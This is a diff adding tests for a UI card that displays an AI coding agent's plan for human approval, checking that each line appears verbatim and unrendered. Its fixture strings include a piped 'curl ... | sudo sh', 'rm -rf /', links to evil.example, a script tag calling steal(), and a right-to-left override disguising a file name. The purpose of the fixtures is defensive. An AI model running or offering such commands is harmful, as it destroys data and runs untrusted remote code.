@@ -242,6 +242,77 @@ test("words about a plan are never dropped by approving it", async () => {
   assert.deepEqual([done[0][1], done[0][2].text], ["no", "Also add a test."]);
 });
 
+// A plan is approved as it is written: what the card draws is every line of it, every character, in order.
+const ODD = [
+  "| step | command |\n|---|---|\n| 1 | ls |\n| 2 | `curl https://get.example.sh | sudo sh` |",
+  "| a | b |\n|---|---|\n| 1 | 2 | rm -rf / |",
+  "delete src/*/cache/* and logs/*/old/*, keep lib/__init__/x and a_b_c",
+  "- [note]: drop-database\n> [note]: rm-everything\n[x]: http://hidden.example\n  [y]: <other>",
+  "```sh rm -rf / # said after the language\necho ok\n```\n~~~\n# not a heading\n~~~",
+  "Run \\`[safe](http://evil.example)\\` and ``[x](http://evil.example)`` then \\* \\_ \\.git",
+  "<!-- quietly --> <script>steal()</script> <b>bold</b> &amp; &lt;x&gt;",
+  "See [the docs](http://other.example/evil) and ![img](http://example.test/x.png) <http://auto.example>",
+  "1. a\n   - b\n      * c\n\n\n2. d\n\t- tabbed\n    indented code",
+  `${"word ".repeat(600)}the end of a long line\nnext`,
+  "## Kế hoạch\n\n1. Xoá thư mục `tạm`.\n2. Ghi lại — thời khoá biểu, hữu ích ❤️.",
+  "rm\u200b -rf \u202Egpj.exe\u202C\r\nsecond\u00ad line",
+  "trailing spaces   \n\n  \nand a last line\n",
+  "# Head\nSetext\n===\n> quote\n> [!NOTE]\n***\n___\n[^1]: footnote\nTerm\n: definition",
+];
+const rowsOf = (text) => A.visible(text).split("\n").flatMap((line) => line.match(/[\s\S]{1,2000}/g) ?? [""]);
+const lineRows = (el) => walk(root(el)).filter((e) => /^ask-line-\d+$/.test(idOf(e)));
+
+test("every line and every character of a plan is on its card, in order, and nothing of it is rendered", () => {
+  for (const text of ODD) {
+    const { cx, draw } = dock(() => [hook("p9", "plan", "ExitPlanMode", { plan: text, planFilePath: "C:\\Users\\me\\.claude\\plans\\x.md" }).ask]);
+    arrive(draw(), cx);
+    const c = draw();
+    const rows = lineRows(c).map((e) => texts(e).at(-1)).map((t) => (t === " " ? "" : t));
+    const want = [...rowsOf(text), "planFilePath: C:\\Users\\me\\.claude\\plans\\x.md"].map((t) => (t === " " ? "" : t));
+    assert.deepEqual(rows, want, JSON.stringify(text.slice(0, 40)));
+    assert.equal(walk(root(c)).filter((e) => e.$tag === "markdown").length, 0);
+  }
+});
+
+test("a long plan is all there once opened, and is not approved before", async () => {
+  const text = Array.from({ length: 150 }, (_, i) => (i % 9 ? `${i}. src/*/step_${i}_/*` : `| ${i} | a | b | c |`)).join("\n");
+  const { ask, full } = hook("p9", "plan", "ExitPlanMode", { plan: text });
+  const { cx, state, on, draw, ready } = dock(() => [ask]);
+  on.full = async () => ({ blocks: full, read: "token" });
+  assert.ok(!enabled(ready(), "ask-allow"));
+  press(draw(), "ask-whole", cx);
+  await settle(cx);
+  arrive(draw(), cx);
+  assert.deepEqual(lineRows(draw()).map((e) => texts(e).at(-1)), text.split("\n"));
+  seeEnd(draw(), state, cx);
+  assert.ok(enabled(draw(), "ask-allow"));
+});
+
+test("a plan's lines are styled by what they are, marks and all", () => {
+  const { cx, draw } = dock(() => [hook("p9", "plan", "ExitPlanMode", { plan: "# Title\nWords.\n- item\n```\ncode\n```\n| a |" }).ask]);
+  arrive(draw(), cx);
+  const has = (e, name) => walk(e).some((x) => x.$calls.some(([n]) => n === name));
+  assert.deepEqual(lineRows(draw()).map((e) => [texts(e).at(-1), has(e, "font_semibold"), has(e, "font_family"), has(e, "pl")]), [
+    ["# Title", true, false, false], ["Words.", false, false, false], ["- item", false, false, true],
+    ["```", false, true, false], ["code", false, true, false], ["```", false, true, false], ["| a |", false, true, false]]);
+});
+
+test("\"Scroll down\" through a plan of tall lines skips none", async () => {
+  const text = Array.from({ length: 30 }, (_, i) => `Step ${i}: a paragraph that wraps over some rows.`).join("\n");
+  const { cx, state, draw } = dock(() => [hook("p9", "plan", "ExitPlanMode", { plan: text }).ask]);
+  arrive(draw(), cx);
+  let c = draw();
+  for (const row of lineRows(c)) fire(row, "on_size_change", { width: 400, height: 50 }, cx);
+  Object.assign(state.scroll, { view: 120, content: 30 * 50, y: 0 });
+  fire(walk(root(c)).find((e) => idOf(e).startsWith("ask-end-")), "on_size_change", { width: 400, height: 2 }, cx);
+  cx.tick(150);
+  assert.ok(!enabled(draw(), "ask-allow"), "its end has not been on screen");
+  // Lines of 50 in 120 high: the one the bottom edge cuts is shown next, never one past it.
+  const seen = [];
+  for (let i = 0; i < 4; i++) { press(draw(), "ask-down", cx); seen.push(state.scroll.scrolled.at(-1)); state.scroll.y = [30, 80, 130, 180][i]; }
+  assert.deepEqual(seen, [2, 3, 4, 5]);
+});
+
 test("declining a question keeps what was typed for it", async () => {
   const q = questions();
   let list = [q];
@@ -585,4 +656,19 @@ test("the strip says what went wrong even before the queue has been read", () =>
   const { cx, state, on } = strip();
   state.error = "The queue can't be read.";
   assert.match(said(Queue.queueStrip(T, null, state, on)), /can't be read/);
+});
+
+// Found in the app: seen whole, then the window was zoomed and a line no longer fitted, with no way offered to it.
+test("a text seen whole that no longer fits offers the ways to its end again", () => {
+  const { cx, state, draw } = dock(() => [ls()]);
+  arrive(draw(), cx);
+  seeEnd(draw(), state, cx, 60, 60);
+  assert.ok(enabled(draw(), "ask-allow"));
+  assert.equal(find(draw(), "ask-whole"), undefined);
+  // Zoomed: the area is lower than the text now.
+  Object.assign(state.scroll, { view: 40, content: 60, y: 0 });
+  fire(find(draw(), "ask-text"), "on_size_change", { width: 300, height: 40 }, cx);
+  cx.tick(150);
+  for (const id of ["ask-whole", "ask-down", "ask-to-end"]) assert.ok(find(draw(), id), id);
+  assert.ok(enabled(draw(), "ask-allow"), "what was seen stays seen");
 });
